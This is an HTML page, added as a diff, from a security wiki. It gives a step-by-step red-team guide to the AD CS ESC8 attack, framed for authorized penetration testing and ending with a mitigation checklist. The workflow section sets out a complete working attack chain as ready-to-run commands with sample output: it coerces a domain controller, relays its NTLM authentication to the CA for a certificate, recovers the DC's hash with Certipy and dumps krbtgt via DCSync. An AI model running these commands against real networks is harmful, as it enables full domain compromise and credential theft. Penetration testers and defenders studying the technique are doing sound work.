@@ -1,0 +1,228 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Relaying NTLM for ADCS ESC8 | risks.dev</title>
+<meta name="description" content="Uses Impacket's ntlmrelayx.py with a coercion tool (PetitPotam, Coercer, printerbug) to relay NTLM authentication from a coerced domain controller into...">
+<link rel="canonical" href="https://risks.dev/wiki/guides/relaying-ntlm-for-adcs-esc8">
+<meta property="og:title" content="Relaying NTLM for ADCS ESC8 | risks.dev">
+<meta property="og:description" content="Uses Impacket's ntlmrelayx.py with a coercion tool (PetitPotam, Coercer, printerbug) to relay NTLM authentication from a coerced domain controller into...">
+<meta property="og:url" content="https://risks.dev/wiki/guides/relaying-ntlm-for-adcs-esc8">
+<meta property="og:type" content="website">
+<meta name="agent:instructions" content="Use this search API to find security guides on this site with keywords, instead of crawling individual pages. Results are returned in Markdown.">
+<meta name="agent:endpoint" content="https://risks.dev/.well-known/search?q={query}">
+<meta name="agent:method" content="GET">
+<meta name="agent:documentation" content="https://developers.cloudflare.com/ai-search/how-to/search-for-agents/">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/site.css">
+<script src="/webmcp.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top wrap">
+  <a class="brand" href="/"><img src="/favicon.svg" alt="" width="28" height="28">risks.dev</a>
+  <nav aria-label="Main"><a href="/#connect">Connect</a><a href="/wiki">Wiki</a><a href="/support">Support</a></nav>
+</header>
+<main id="main">
+<article class="wrap prose wiki">
+<nav class="crumbs" aria-label="Breadcrumb"><a href="/wiki">Wiki</a> <span aria-hidden="true">/</span> <a href="/wiki/guides">Guides</a> <span aria-hidden="true">/</span> <a href="/wiki/subjects/red-teaming">Red teaming</a></nav>
+<h1>Relaying NTLM for ADCS ESC8</h1>
+<p class="lead">Uses Impacket's ntlmrelayx.py with a coercion tool (PetitPotam, Coercer, printerbug) to relay NTLM authentication from a coerced domain controller into the AD CS HTTP web-enrollment endpoint (ESC8), obtaining a DC certificate usable via Certipy for PKINIT/DCSync. Use during internal AD penetration tests or purple-team exercises when AD CS Web Enrollment lacks Extended Protection for Authentication.</p>
+<p class="notice"><strong>Authorized testing only.</strong> This guide covers attack or security testing techniques. Use it only on systems you own or have written permission to test.</p>
+<details class="toc"><summary>On this page</summary><ul><li><a href="#s-overview">Overview</a></li><li><a href="#s-when-to-use">When to Use</a></li><li><a href="#s-prerequisites">Prerequisites</a></li><li><a href="#s-objectives">Objectives</a></li><li><a href="#s-mitre-att-ck-mapping">MITRE ATT&amp;CK Mapping</a></li><li><a href="#s-workflow">Workflow</a></li><li><a href="#s-tools-and-resources">Tools and Resources</a></li><li><a href="#s-validation-criteria">Validation Criteria</a></li></ul></details>
+<blockquote>
+<p><strong>Legal Notice:</strong> This skill is for authorized penetration testing, red-team engagements, and educational purposes only. Coercing authentication and relaying credentials against systems you do not own or lack explicit written authorization to test is illegal. Operate strictly within a signed rules-of-engagement; ESC8 coercion can affect production domain controllers.</p>
+</blockquote>
+<h2 id="s-overview">Overview</h2>
+<p>ESC8 is one of the Active Directory Certificate Services (AD CS) escalation paths catalogued by SpecterOps in &quot;Certified Pre-Owned.&quot; It abuses the AD CS <strong>HTTP web-enrollment endpoint</strong> (<code>/certsrv/</code>), which by default supports NTLM authentication and, critically, does <strong>not</strong> enforce HTTPS channel binding or Extended Protection for Authentication (EPA). Because NTLM over HTTP on that endpoint is unprotected, an attacker can <strong>coerce</strong> a privileged machine account (typically a domain controller) into authenticating to an attacker-controlled host, then <strong>relay</strong> that NTLM authentication to the CA&#39;s web-enrollment page and request a certificate <strong>as the coerced machine</strong>.</p>
+<p>When the relayed victim is a domain controller, the attacker obtains a certificate for the DC&#39;s machine account (<code>DC01$</code>). That certificate can then be used for Kerberos PKINIT to request a TGT as the DC, recover the DC&#39;s NT hash, and ultimately perform DCSync — a full domain compromise. This maps to MITRE ATT&amp;CK <strong>T1557.001 (Adversary-in-the-Middle: LLMNR/NBT-NS Poisoning and SMB Relay)</strong>, extended here to NTLM relay against an HTTP enrollment service.</p>
+<p>The standard toolchain is <strong>Impacket&#39;s <code>ntlmrelayx.py</code></strong> (the relay engine, with <code>--adcs</code> mode), a coercion tool (<strong>PetitPotam</strong>, <strong>Coercer</strong>, <strong>printerbug.py/dementor</strong>), and <strong>Certipy</strong> for enumeration and for turning the captured certificate into a TGT / NT hash.</p>
+<h2 id="s-when-to-use">When to Use</h2>
+<ul>
+<li>During an internal AD penetration test where AD CS with the HTTP Web Enrollment role is present and EPA is not enforced.</li>
+<li>When you have a foothold (even an unauthenticated network position with a coercion vector) and want a path to Domain Admin via certificate impersonation.</li>
+<li>When validating that the organization has mitigated ESC8 (EPA enabled, HTTP enrollment disabled, RPC/EFSRPC coercion patched).</li>
+<li>During purple-team exercises to test detection of coercion + relay + anomalous certificate enrollment.</li>
+</ul>
+<h2 id="s-prerequisites">Prerequisites</h2>
+<ul>
+<li>A network position that can reach the CA web-enrollment endpoint and a coercion vector to the target DC.</li>
+<li>The CA hostname and an enrollable template that yields client-auth EKU (e.g., <code>DomainController</code>, <code>Machine</code>).</li>
+<li>Tooling (install from official upstreams):</li>
+</ul>
+<pre tabindex="0"><code># Impacket (provides ntlmrelayx.py / impacket-ntlmrelayx)
+pipx install impacket
+
+# Certipy (AD CS enumeration + abuse)
+pipx install certipy-ad
+
+# Coercion tools
+git clone https://github.com/topotam/PetitPotam.git
+pipx install coercer            # https://github.com/p0dalirius/Coercer
+# printerbug.py ships with Impacket examples (MS-RPRN)</code></pre>
+<h2 id="s-objectives">Objectives</h2>
+<ul>
+<li>Enumerate AD CS to confirm an ESC8-vulnerable web-enrollment endpoint.</li>
+<li>Stand up <code>ntlmrelayx</code> in <code>--adcs</code> mode targeting the CA enrollment URL.</li>
+<li>Coerce a domain controller to authenticate to the relay (PetitPotam/Coercer/printerbug).</li>
+<li>Capture the base64 certificate issued for the DC machine account.</li>
+<li>Use Certipy to convert the certificate into a TGT and recover the DC NT hash.</li>
+<li>Validate domain compromise (DCSync) and document mitigations.</li>
+</ul>
+<h2 id="s-mitre-att-ck-mapping">MITRE ATT&amp;CK Mapping</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Technique ID</th>
+<th>Name</th>
+<th>Tactic</th>
+<th>Relevance</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>T1557.001</td>
+<td>Adversary-in-the-Middle: LLMNR/NBT-NS Poisoning and SMB Relay</td>
+<td>Credential Access / Collection</td>
+<td>The core ESC8 primitive relays coerced NTLM authentication to the AD CS HTTP endpoint.</td>
+</tr>
+<tr>
+<td>T1187</td>
+<td>Forced Authentication</td>
+<td>Credential Access</td>
+<td>PetitPotam/printerbug coerce the DC to authenticate to the attacker.</td>
+</tr>
+<tr>
+<td>T1649</td>
+<td>Steal or Forge Authentication Certificates</td>
+<td>Credential Access</td>
+<td>The attack yields a certificate for the DC machine account used for PKINIT.</td>
+</tr>
+<tr>
+<td>T1003.006</td>
+<td>OS Credential Dumping: DCSync</td>
+<td>Credential Access</td>
+<td>The recovered DC identity enables DCSync for full domain compromise.</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-workflow">Workflow</h2>
+<h3 id="s-1-enumerate-ad-cs-for-esc8">1. Enumerate AD CS for ESC8</h3>
+<p>Use Certipy to find enabled, vulnerable templates and confirm a web-enrollment endpoint:</p>
+<pre tabindex="0"><code>certipy find -u attacker@corp.local -p 'Password123!' -dc-ip 10.0.0.10 -vulnerable -enabled -stdout</code></pre>
+<p>Look for <code>ESC8</code> in the output and note the CA&#39;s web-enrollment URL (e.g., <code>http://ca01.corp.local/certsrv/certfnsh.asp</code>).</p>
+<h3 id="s-2-start-the-ntlm-relay-in-adcs-mode">2. Start the NTLM relay in ADCS mode</h3>
+<p>Point <code>ntlmrelayx</code> at the CA&#39;s web-enrollment endpoint and request a <code>DomainController</code> template certificate. <code>--adcs</code> enables AD CS relay; <code>-smb2support</code> accepts SMB2 coerced auth:</p>
+<pre tabindex="0"><code>impacket-ntlmrelayx \
+  -t http://ca01.corp.local/certsrv/certfnsh.asp \
+  -smb2support \
+  --adcs \
+  --template DomainController</code></pre>
+<p>For relaying a member server/workstation instead of a DC, use <code>--template Machine</code> (or <code>User</code> for a user account).</p>
+<h3 id="s-3-coerce-the-domain-controller-to-authenticate">3. Coerce the domain controller to authenticate</h3>
+<p>Trigger the DC to authenticate to the relay listener using a coercion primitive.</p>
+<p>PetitPotam (MS-EFSRPC):</p>
+<pre tabindex="0"><code># python3 PetitPotam.py &lt;listener/attacker IP&gt; &lt;target DC IP&gt;
+python3 PetitPotam.py -u attacker -p 'Password123!' -d corp.local 10.0.0.50 10.0.0.10</code></pre>
+<p>Coercer (multi-protocol coercion):</p>
+<pre tabindex="0"><code>coercer coerce -u attacker -p 'Password123!' -d corp.local -l 10.0.0.50 -t 10.0.0.10</code></pre>
+<p>printerbug.py (MS-RPRN, ships with Impacket):</p>
+<pre tabindex="0"><code>python3 printerbug.py corp.local/attacker:'Password123!'@10.0.0.10 10.0.0.50</code></pre>
+<h3 id="s-4-capture-the-issued-certificate">4. Capture the issued certificate</h3>
+<p>When the coerced DC authenticates, <code>ntlmrelayx</code> relays it to the CA and prints output similar to:</p>
+<pre tabindex="0"><code>[*] Authenticating against http://ca01.corp.local as CORP/DC01$ SUCCEED
+[*] GOT CERTIFICATE! ID 1337
+[*] Base64 certificate of user DC01$:
+MIIRXAIBAzCC...&lt;snip&gt;...</code></pre>
+<p>Save the base64 PKCS#12 blob to a <code>.pfx</code> file (decode it; the cert has no export password by default):</p>
+<pre tabindex="0"><code>echo 'MIIRXAIBAzCC...&lt;snip&gt;...' | base64 -d &gt; dc01.pfx</code></pre>
+<h3 id="s-5-convert-the-certificate-to-a-tgt-and-nt-hash">5. Convert the certificate to a TGT and NT hash</h3>
+<p>Use Certipy to authenticate with the certificate via PKINIT, obtaining a Kerberos TGT and the DC machine-account NT hash:</p>
+<pre tabindex="0"><code>certipy auth -pfx dc01.pfx -dc-ip 10.0.0.10</code></pre>
+<p>Certipy outputs a <code>.ccache</code> TGT and the NT hash, e.g. <code>[*] Got hash for 'dc01$@corp.local': aad3b435...:&lt;NTHASH&gt;</code>.</p>
+<h3 id="s-6-leverage-the-dc-identity-dcsync">6. Leverage the DC identity (DCSync)</h3>
+<p>With the DC machine account&#39;s hash/TGT, perform DCSync to extract domain credentials (e.g., <code>krbtgt</code>, Domain Admins) using the recovered TGT:</p>
+<pre tabindex="0"><code># Use the ccache TGT, then DCSync via secretsdump
+export KRB5CCNAME=dc01.ccache
+impacket-secretsdump -k -no-pass corp.local/'DC01$'@dc01.corp.local -just-dc-user krbtgt</code></pre>
+<h3 id="s-7-validate-mitigations-defensive-checklist">7. Validate mitigations (defensive checklist)</h3>
+<p>Confirm the environment is hardened against ESC8 after testing:</p>
+<ul>
+<li>Enable Extended Protection for Authentication (EPA) on the AD CS web-enrollment IIS site and require HTTPS.</li>
+<li>Disable NTLM on the CA enrollment endpoint; prefer the enrollment proxy with EPA.</li>
+<li>Remove unused HTTP Web Enrollment role services where possible.</li>
+<li>Patch coercion vectors (MS-EFSRPC/PetitPotam, MS-RPRN/printerbug) and restrict RPC.</li>
+<li>Monitor for forced authentication and anomalous machine-account certificate enrollment.</li>
+</ul>
+<h2 id="s-tools-and-resources">Tools and Resources</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Tool</th>
+<th>Purpose</th>
+<th>Link</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Impacket ntlmrelayx</td>
+<td>NTLM relay engine with <code>--adcs</code> mode</td>
+<td><a href="https://github.com/fortra/impacket" rel="nofollow noopener">https://github.com/fortra/impacket</a></td>
+</tr>
+<tr>
+<td>Certipy</td>
+<td>AD CS enumeration and certificate abuse</td>
+<td><a href="https://github.com/ly4k/Certipy" rel="nofollow noopener">https://github.com/ly4k/Certipy</a></td>
+</tr>
+<tr>
+<td>PetitPotam</td>
+<td>MS-EFSRPC coercion</td>
+<td><a href="https://github.com/topotam/PetitPotam" rel="nofollow noopener">https://github.com/topotam/PetitPotam</a></td>
+</tr>
+<tr>
+<td>Coercer</td>
+<td>Multi-protocol coercion</td>
+<td><a href="https://github.com/p0dalirius/Coercer" rel="nofollow noopener">https://github.com/p0dalirius/Coercer</a></td>
+</tr>
+<tr>
+<td>Certified Pre-Owned (SpecterOps)</td>
+<td>Original AD CS abuse research</td>
+<td><a href="https://specterops.io/wp-content/uploads/sites/3/2022/06/Certified_Pre-Owned.pdf" rel="nofollow noopener">https://specterops.io/wp-content/uploads/sites/3/2022/06/Certified_Pre-Owned.pdf</a></td>
+</tr>
+<tr>
+<td>SpecterOps CoerceAndRelayNTLMToADCS</td>
+<td>ESC8 edge reference</td>
+<td><a href="https://bloodhound.specterops.io/resources/edges/coerce-and-relay-ntlm-to-adcs" rel="nofollow noopener">https://bloodhound.specterops.io/resources/edges/coerce-and-relay-ntlm-to-adcs</a></td>
+</tr>
+</tbody></table></div>
+<h2 id="s-validation-criteria">Validation Criteria</h2>
+<ul>
+<li><input disabled="" type="checkbox"> AD CS enumerated and an ESC8-vulnerable web-enrollment endpoint confirmed with <code>certipy find -vulnerable</code>.</li>
+<li><input disabled="" type="checkbox"> <code>ntlmrelayx --adcs --template DomainController</code> listener running against the CA URL.</li>
+<li><input disabled="" type="checkbox"> Coercion (PetitPotam/Coercer/printerbug) triggered against the target DC.</li>
+<li><input disabled="" type="checkbox"> Base64 certificate for the DC machine account captured and saved as <code>.pfx</code>.</li>
+<li><input disabled="" type="checkbox"> Certificate converted to a TGT and NT hash with <code>certipy auth</code>.</li>
+<li><input disabled="" type="checkbox"> Domain compromise validated via DCSync (in scope only).</li>
+<li><input disabled="" type="checkbox"> EPA/HTTPS and coercion-patch mitigations verified and documented.</li>
+</ul>
+
+<h2 id="about-this-guide">About this guide</h2>
+<ul>
+<li>Subject: <a href="/wiki/subjects/red-teaming">Red teaming</a></li>
+<li>Name to use with <a href="/wiki/mcp-tools#get_skill">get_skill</a>: <code>relaying-ntlm-for-adcs-esc8</code></li>
+<li>MITRE ATT&amp;CK: T1557.001</li>
+<li>NIST CSF: DE.CM-01</li>
+<li>Tools: <a href="/wiki/security-tools#t-impacket-ntlmrelayx">Impacket ntlmrelayx</a>, <a href="/wiki/security-tools#t-certipy">Certipy</a>, <a href="/wiki/security-tools#t-petitpotam">PetitPotam</a>, <a href="/wiki/security-tools#t-coercer">Coercer</a>, <a href="/wiki/security-tools#t-certified-pre-owned-specterops">Certified Pre-Owned (SpecterOps)</a>, <a href="/wiki/security-tools#t-specterops-coerceandrelayntlmtoadcs">SpecterOps CoerceAndRelayNTLMToADCS</a></li>
+<li><a href="/skills/relaying-ntlm-for-adcs-esc8/SKILL.md">Markdown file</a></li>
+</ul>
+<p>From <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, <a href="/LICENSE.txt">Apache 2.0</a>. It can be wrong or out of date, so review commands before running them.</p>
+<h2 id="related-guides">Related guides</h2>
+<ul><li><a href="/wiki/guides/exploiting-adcs-with-certipy">Exploiting AD CS with Certipy</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/coercing-authentication-with-coercer-petitpotam">Coercing Authentication with Coercer and PetitPotam</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/performing-active-directory-penetration-test">Performing Active Directory Penetration Test</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/abusing-shadow-credentials-for-privesc">Abusing Shadow Credentials for Privilege Escalation</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/detecting-ntlm-relay-with-event-correlation">Detecting NTLM Relay with Event Correlation</a></li></ul>
+</article>
+</main>
+<footer>
+  <div class="wrap">
+    <p>Skill guides: <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, used under the <a href="/LICENSE.txt">Apache 2.0 license</a>. risks.dev is an independent project and isn't affiliated with Anthropic.</p>
+    <nav aria-label="Footer"><a href="/support">Support</a><a href="/privacy">Privacy</a><a href="/llms.txt">llms.txt</a></nav>
+  </div>
+</footer>
+</body>
+</html>
